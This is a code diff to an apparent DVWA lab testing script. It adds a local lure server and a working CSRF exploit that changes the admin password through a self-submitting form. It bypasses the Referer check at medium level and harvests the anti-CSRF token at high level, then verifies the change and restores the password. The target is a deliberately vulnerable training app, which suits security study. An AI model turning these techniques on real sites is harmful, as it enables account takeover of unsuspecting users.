@@ -11,10 +11,13 @@ explicit permission to test.
 """
 
 import argparse
+import http.server
 import re
 import sys
+import threading
 import time
 from shutil import get_terminal_size
+from urllib.parse import urlsplit
 
 import requests
 
@@ -115,6 +118,44 @@ pretty_print = PrettyPrint()
 def normalize_url(url):
     """Use 127.0.0.1 instead of localhost and drop any trailing slash."""
     return url.replace("://localhost", "://127.0.0.1").rstrip("/")
+
+
+def spawn_http_server(
+    body: str,
+    host: str = "127.0.0.1",
+    port: int = 0,
+    content_type: str = "text/html; charset=utf-8",
+):
+    """Serve one page from a throwaway HTTP server and return (server, url).
+
+    The server listens on `host:port` (port 0 picks a free one, and a busy port
+    falls back to one) in a daemon thread. Stop it with `server.shutdown()` and
+    `server.server_close()`.
+    """
+    payload = body.encode("utf-8")
+
+    class _PageHandler(http.server.BaseHTTPRequestHandler):
+        def do_GET(self):
+            self.send_response(200)
+            self.send_header("Content-Type", content_type)
+            self.send_header("Content-Length", str(len(payload)))
+            self.end_headers()
+            self.wfile.write(payload)
+
+        def log_message(self, format: str, *args: object) -> None:
+            """Keep request logging off the console."""
+
+    try:
+        server = http.server.ThreadingHTTPServer((host, port), _PageHandler)
+    except OSError:
+        if not port:
+            raise
+        server = http.server.ThreadingHTTPServer((host, 0), _PageHandler)
+
+    threading.Thread(target=server.serve_forever, daemon=True).start()
+
+    url_host = f"[{host}]" if ":" in host else host
+    return server, f"http://{url_host}:{server.server_address[1]}/"
 
 
 def get_csrf_token(session, url, page, optional=False):
@@ -245,8 +286,116 @@ def command_injection(session, url, level):
     return "Pwned" in r.text
 
 
-def csrf(session, url, level):
-    return False
+CSRF_PORT = 8484
+
+
+def csrf(
+    session: requests.Session,
+    url: str,
+    level: str,
+    browser,
+    username: str = "admin",
+    password: str = "password",
+    port: int = CSRF_PORT,
+) -> bool:
+    """Execute CSRF tests against DVWA's CSRF module using a spawned lure site."""
+    s = session
+    host = urlsplit(url).hostname or "127.0.0.1"
+    new_password = "Pwned123" if password != "Pwned123" else "Pwned124"
+
+    if level == "low":
+        # No anti-CSRF token and no origin check: any page can change the password.
+        token = None
+    elif level == "medium":
+        # The Referer must contain SERVER_NAME, which a lure served from the
+        # target's host on another port satisfies.
+        token = None
+    elif level == "high":
+        # The token is required and a cross-origin page cannot read it, so it is
+        # harvested with the authenticated session and carried by the lure.
+        token = get_csrf_token(s, url, "vulnerabilities/csrf/")
+    elif level == "impossible":
+        # Not exploitable at this level.
+        #
+        # Why it's safe:
+        #   - Anti-CSRF token: checkToken() rejects any state-changing request
+        #     without the session's current token, which a cross-origin page
+        #     cannot read because of the same-origin policy.
+        #   - Current password required: password_current is verified against
+        #     the stored hash with a prepared statement, so even a forged
+        #     request carrying a leaked token cannot complete the change.
+        #   - Session-scoped target: the UPDATE only rewrites the password of
+        #     dvwaCurrentUser().
+        #
+        # Reference implementation:
+        # https://github.com/digininja/DVWA/blob/master/vulnerabilities/csrf/source/impossible.php
+        return False
+    else:
+        raise ValueError(f"Unknown level: {level!r}")
+
+    token_input = (
+        f'  <input type="hidden" name="user_token" value="{token}">' if token else ""
+    )
+    page_html = f"""<html><body>
+<form action="{url}/vulnerabilities/csrf/" method="GET">
+  <input type="hidden" name="password_new" value="{new_password}">
+  <input type="hidden" name="password_conf" value="{new_password}">
+  <input type="hidden" name="Change" value="Change">
+{token_input}
+</form>
+<script>document.forms[0].submit();</script>
+</body></html>"""
+
+    server, lure_url = spawn_http_server(page_html, host, port)
+
+    try:
+        context = browser.new_context()
+        try:
+            context.add_cookies(
+                [{"name": c.name, "value": c.value, "url": url} for c in s.cookies]
+            )
+            page = context.new_page()
+            page.goto(lure_url, wait_until="commit", timeout=5000)
+
+            # The lure submits itself; wait for the browser to land on DVWA.
+            for _ in range(30):
+                if "/vulnerabilities/csrf/" in page.url:
+                    break
+                page.wait_for_timeout(100)
+
+            landed = page.url
+        finally:
+            context.close()
+    finally:
+        server.shutdown()
+        server.server_close()
+
+    if "/vulnerabilities/csrf/" not in landed:
+        return False
+
+    # Verify: only a real password change lets a fresh session log in.
+    try:
+        login(url, username, new_password)
+    except RuntimeError:
+        return False
+
+    # Restore the credential so later modules and re-runs keep working.
+    restore = {"password_new": password, "password_conf": password, "Change": "Change"}
+    if level == "high":
+        token = get_csrf_token(s, url, "vulnerabilities/csrf/")
+        assert token is not None  # optional=False raises instead of returning None
+        restore["user_token"] = token
+
+    r = s.get(
+        f"{url}/vulnerabilities/csrf/", params=restore, headers={"Referer": f"{url}/"}
+    )
+    if "Password Changed." not in r.text:
+        raise RuntimeError(
+            "[csrf] Exploit succeeded but the password could not be restored;"
+            f" the password of '{username}' is now {new_password!r}"
+        )
+
+    return True
 
 
 def file_inclusion(session, url, level):
@@ -417,7 +566,7 @@ MODULES = {
     "api": api,
 }
 
-BROWSER_MODULES = {"xss_dom", "xss_reflected", "xss_stored"}
+BROWSER_MODULES = {"csrf", "xss_dom", "xss_reflected", "xss_stored"}
 
 
 def main():
@@ -435,6 +584,12 @@ def main():
     )
     parser.add_argument(
         "--modules", help="Comma-separated module names. Omit to run all."
+    )
+    parser.add_argument(
+        "--csrf-port",
+        type=int,
+        default=CSRF_PORT,
+        help="Port for the fake website spawned by the csrf module (default: 8484)",
     )
     parser.add_argument(
         "--list-modules", action="store_true", help="List modules and exit"
@@ -505,6 +660,16 @@ def main():
                 if name == "brute_force":
                     result = MODULES[name](
                         session, args.url, args.security, args.username, args.password
+                    )
+                elif name == "csrf":
+                    result = MODULES[name](
+                        session,
+                        args.url,
+                        args.security,
+                        browser,
+                        username=args.username,
+                        password=args.password,
+                        port=args.csrf_port,
                     )
                 elif name in BROWSER_MODULES:
                     result = MODULES[name](session, args.url, args.security, browser)
